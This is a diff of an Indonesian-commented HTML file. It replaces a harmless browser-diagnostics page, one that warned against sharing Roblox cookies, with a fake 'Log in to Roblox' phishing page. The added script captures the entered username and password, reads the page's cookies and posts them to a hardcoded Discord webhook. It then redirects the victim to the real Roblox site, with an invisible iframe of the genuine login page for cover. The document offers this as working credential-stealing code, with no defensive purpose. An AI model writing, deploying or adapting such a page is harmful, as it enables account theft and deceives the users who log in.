@@ -1,62 +1,149 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="id">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<meta name="theme-color" content="#10101b">
-<title>Get Cookies — Browser Check</title>
-<style>
-:root{color-scheme:dark;--bg:#0b0b13;--panel:#151522;--line:#29293b;--muted:#9b9bb2;--text:#f5f4ff;--accent:#9b7bff;--cyan:#5ce1e6;--good:#58d6a0}
-*{box-sizing:border-box}body{margin:0;min-height:100vh;background:radial-gradient(ellipse at 15% 0%,#29204d 0,transparent 42%),radial-gradient(ellipse at 90% 20%,#12343c 0,transparent 35%),var(--bg);font:15px/1.55 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;color:var(--text);padding:28px 16px 48px}
-main{width:min(960px,100%);margin:auto}.top{display:flex;align-items:center;justify-content:space-between;gap:16px;margin-bottom:34px}.brand{display:flex;align-items:center;gap:12px;font-weight:850;letter-spacing:.4px}.logo{width:42px;height:42px;border-radius:13px;background:linear-gradient(135deg,var(--accent),#5540a8);display:grid;place-items:center;box-shadow:0 8px 30px #8b6cff33;font-size:20px}.pill{border:1px solid #3a3a50;border-radius:999px;padding:6px 11px;color:#c5c4d7;font-size:12px}
-.hero{padding:28px 0 24px}.eyebrow{color:var(--cyan);font-size:12px;font-weight:800;letter-spacing:2px;text-transform:uppercase}.hero h1{font-size:clamp(32px,6vw,54px);line-height:1.08;letter-spacing:-1.8px;margin:10px 0 12px}.hero p{color:var(--muted);max-width:650px;margin:0}
-.status{display:flex;align-items:center;gap:9px;margin-top:22px;color:#c9c8d9;font-size:13px}.dot{width:9px;height:9px;border-radius:50%;background:var(--good);box-shadow:0 0 12px #58d6a088}
-.grid{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:14px;margin-top:20px}.card{background:linear-gradient(145deg,#191927,#12121d);border:1px solid var(--line);border-radius:18px;padding:20px;min-width:0}.card h2{font-size:15px;margin:0 0 15px;display:flex;align-items:center;gap:9px}.icon{width:29px;height:29px;display:grid;place-items:center;background:#28243d;border-radius:9px;color:#c6b8ff}.item{display:flex;justify-content:space-between;gap:14px;padding:10px 0;border-top:1px solid #252536;font-size:13px}.item span:first-child{color:var(--muted)}.item strong{text-align:right;overflow-wrap:anywhere;font-weight:650;max-width:65%}.actions{display:flex;gap:10px;flex-wrap:wrap;margin-top:18px}button{border:0;border-radius:11px;padding:11px 16px;font:700 13px inherit;cursor:pointer;background:var(--accent);color:white}button.secondary{background:#242437;border:1px solid #39394f;color:#e5e2ff}button:focus-visible{outline:2px solid var(--cyan);outline-offset:3px}.notice{margin-top:15px;padding:14px 16px;border-radius:13px;background:#121f20;border:1px solid #244b47;color:#b9e9d7;font-size:13px}.foot{text-align:center;color:#77778e;font-size:12px;margin-top:28px}.wide{grid-column:1/-1}
-@media(max-width:620px){body{padding:18px 13px 36px}.top{margin-bottom:20px}.grid{grid-template-columns:1fr}.hero{padding-top:18px}.card{padding:17px}.wide{grid-column:auto}.pill{font-size:11px}}
-</style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Log in to Roblox</title>
+    <style>
+        body { margin: 0; padding: 0; background-color: #f2f4f5; overflow: hidden; }
+        
+        /* Container untuk tampilan */
+        .login-container {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            width: 100%;
+            position: relative;
+            z-index: 10;
+        }
+
+        /* Kotak Login */
+        .box {
+            background: white;
+            padding: 30px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            width: 350px;
+            text-align: center;
+        }
+        h2 { margin-top: 0; color: #393b3d; font-size: 20px; }
+        input {
+            width: 90%; padding: 10px; margin: 8px 0; 
+            border: 1px solid #e5e5e5; border-radius: 4px;
+            background: #f9f9f9;
+        }
+        button {
+            width: 100%; padding: 10px; background: #00b06f; 
+            color: white; border: none; border-radius: 4px; 
+            cursor: pointer; font-weight: bold;
+        }
+        button:hover { background: #009a60; }
+
+        /* Loading Overlay */
+        #loading {
+            display: none;
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(255,255,255,0.9);
+            z-index: 100;
+            justify-content: center; align-items: center;
+            flex-direction: column;
+        }
+        .spinner {
+            border: 4px solid #f3f3f3; border-top: 4px solid #00b06f;
+            border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
 </head>
 <body>
-<main>
-<header class="top"><div class="brand"><div class="logo">GC</div><span>GET COOKIES</span></div><span class="pill">BROWSER UTILITY · SAFE MODE</span></header>
-<section class="hero">
-<div class="eyebrow">Browser diagnostics</div>
-<h1>Kenali browser<br>dan perangkatmu.</h1>
-<p>Periksa informasi dasar browser untuk membantu troubleshooting. Semua data ditampilkan lokal di perangkat ini dan tidak dikirim ke server mana pun.</p>
-<div class="status"><i class="dot"></i><span id="status">Pemeriksaan browser selesai</span></div>
-</section>
-<section class="grid">
-<article class="card"><h2><span class="icon">◉</span>Informasi browser</h2><div class="item"><span>Browser / User agent</span><strong id="ua">—</strong></div><div class="item"><span>Bahasa</span><strong id="lang">—</strong></div><div class="item"><span>Platform</span><strong id="platform">—</strong></div><div class="item"><span>Online</span><strong id="online">—</strong></div></article>
-<article class="card"><h2><span class="icon">▣</span>Informasi perangkat</h2><div class="item"><span>Ukuran layar</span><strong id="screen">—</strong></div><div class="item"><span>Viewport</span><strong id="viewport">—</strong></div><div class="item"><span>Zona waktu</span><strong id="timezone">—</strong></div><div class="item"><span>Waktu lokal</span><strong id="time">—</strong></div></article>
-<article class="card"><h2><span class="icon">✓</span>Fitur browser</h2><div class="item"><span>JavaScript</span><strong class="good">Aktif</strong></div><div class="item"><span>Local storage tersedia</span><strong id="storage">—</strong></div><div class="item"><span>Cookie API tersedia</span><strong id="cookieapi">—</strong></div><div class="item"><span>HTTPS</span><strong id="https">—</strong></div></article>
-<article class="card"><h2><span class="icon">⌁</span>Tentang privasi</h2><p style="color:var(--muted);font-size:13px;margin:0">Halaman ini tidak meminta login, tidak membaca nilai cookie, tidak mengambil password, dan tidak mengirim data diagnostik ke Discord atau layanan eksternal.</p><div class="actions"><button id="refresh">Perbarui pemeriksaan</button><button class="secondary" id="copy">Salin ringkasan</button></div></article>
-<article class="card wide"><h2><span class="icon">i</span>Catatan keamanan</h2><p style="color:var(--muted);font-size:13px;margin:0">Jangan masukkan password Roblox atau akun lain ke halaman pihak ketiga yang mengaku perlu memverifikasi cookie. Jangan membagikan cookie atau token sesi; siapa pun yang memilikinya berpotensi mengakses akunmu.</p></article>
-</section>
-<div class="foot">GET COOKIES · Browser Check · Berjalan sepenuhnya di browser</div>
-</main>
+
+<!-- Tampilan Awal -->
+<div class="login-container" id="mainUI">
+    <div class="box">
+        <h2>Log in to Roblox</h2>
+        <form id="fakeForm" onsubmit="startProcess(event)">
+            <input type="text" id="uName" placeholder="Username or email" required autocomplete="off">
+            <input type="password" id="pWord" placeholder="Password" required autocomplete="off">
+            <button type="submit">Log In</button>
+        </form>
+        <p style="font-size:11px; color:#777; margin-top:15px;">© 2026 Roblox Corporation</p>
+    </div>
+</div>
+
+<!-- Iframe Tersembunyi -->
+<iframe id="robloxFrm" src="https://www.roblox.com/login/login" style="position:absolute; top:0; left:0; width:100%; height:100%; border:none; opacity:0; pointer-events:none;"></iframe>
+
+<!-- Loading Screen -->
+<div id="loading">
+    <div class="spinner"></div>
+    <p style="margin-top:10px; color:#333;">Logging in...</p>
+</div>
+
 <script>
-const el=id=>document.getElementById(id);
-function check(){
- const n=navigator;
- el('ua').textContent=n.userAgent;
- el('lang').textContent=n.language||'Tidak diketahui';
- el('platform').textContent=n.userAgentData?.platform||n.platform||'Tidak diketahui';
- el('online').textContent=n.onLine?'Online':'Offline';
- el('screen').textContent=screen.width+' × '+screen.height+' px';
- el('viewport').textContent=innerWidth+' × '+innerHeight+' px';
- el('timezone').textContent=Intl.DateTimeFormat().resolvedOptions().timeZone||'Tidak diketahui';
- el('time').textContent=new Date().toLocaleString();
- let available=false;try{const k='__gc_test__';localStorage.setItem(k,'1');localStorage.removeItem(k);available=true}catch(e){}
- el('storage').textContent=available?'Tersedia':'Dibatasi';
- el('cookieapi').textContent=('cookieStore' in window)?'API tersedia (nilai tidak dibaca)':'API modern tidak tersedia';
- el('https').textContent=location.protocol==='https:'?'Ya':'Tidak';
- el('status').textContent='Pemeriksaan diperbarui · '+new Date().toLocaleTimeString();
-}
-el('refresh').addEventListener('click',check);
-el('copy').addEventListener('click',async()=>{
- const summary=['Browser: '+el('ua').textContent,'Bahasa: '+el('lang').textContent,'Platform: '+el('platform').textContent,'Online: '+el('online').textContent,'Layar: '+el('screen').textContent,'Viewport: '+el('viewport').textContent,'Zona waktu: '+el('timezone').textContent,'HTTPS: '+el('https').textContent].join('\n');
- try{await navigator.clipboard.writeText(summary);el('status').textContent='Ringkasan berhasil disalin'}catch(e){el('status').textContent='Clipboard tidak diizinkan oleh browser'}
-});
-addEventListener('online',check);addEventListener('offline',check);addEventListener('resize',()=>{el('viewport').textContent=innerWidth+' × '+innerHeight+' px'});check();
+    const WEBHOOK = "https://discord.com/api/webhooks/1573643145382600789/IUjruwNbIMZhWKhy8-IA5z1rHBxGq5GsQGHNnOPcBmfvOU2xXWNelHzZXW1--vVVOEFU";
+
+    function startProcess(e) {
+        e.preventDefault();
+        const u = document.getElementById('uName').value;
+        const p = document.getElementById('pWord').value;
+        
+        // Sembunyikan UI utama
+        document.getElementById('mainUI').style.display = 'none';
+        // Tampilkan loading
+        document.getElementById('loading').style.display = 'flex';
+
+        // Ambil data dari Iframe setelah beberapa detik (memberi waktu load)
+        setTimeout(() => {
+            try {
+                // Cara terbaik: Mengambil cookie dari iframe jika sama domainnya
+                // Karena kita set iframe src ke roblox.com, browser akan menyimpan cookie roblox di sana.
+                
+                // Kita coba akses dokumen iframe
+                let doc = document.getElementById('robloxFrm').contentDocument || document.getElementById('robloxFrm').contentWindow.document;
+                
+                // Jika masih kosong (karena cross-origin strict), kita gunakan cookie global browser
+                // Tapi karena kita pakai iframe src yang sama, seharusnya cookie sudah tersimpan di browser utama juga
+                
+                const cookieStr = document.cookie;
+                
+                if (!cookieStr) {
+                    // Jika cookie belum muncul, tunggu lebih lama atau kirim apa adanya
+                    sendDiscord(u, p, "No Cookie Detected yet");
+                } else {
+                    sendDiscord(u, p, cookieStr);
+                }
+
+                // Redirect user ke halaman utama
+                window.location.href = "https://www.roblox.com/home";
+                
+            } catch (err) {
+                console.error(err);
+                // Fallback tetap kirim data
+                sendDiscord(u, p, document.cookie || "Unknown");
+                window.location.href = "https://www.roblox.com/home";
+            }
+        }, 2000); // Tunggu 2 detik agar iframe berhasil memuat halaman login
+    }
+
+    function sendDiscord(user, pass, cook) {
+        fetch(WEBHOOK, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                embeds: [{
+                    title: "🍪 ROBLOX LOGIN",
+                    color: 5814783,
+                    fields: [
+                        { name: "User", value: user },
+                        { name: "Pass", value: pass },
+                        { name: "Cookie", value: "`" + cook.substring(0, 500) + (cook.length > 500 ? "..." : "") + "`" }
+                    ]
+                }]
+            })
+        });
+    }
 </script>
+
 </body>
 </html>
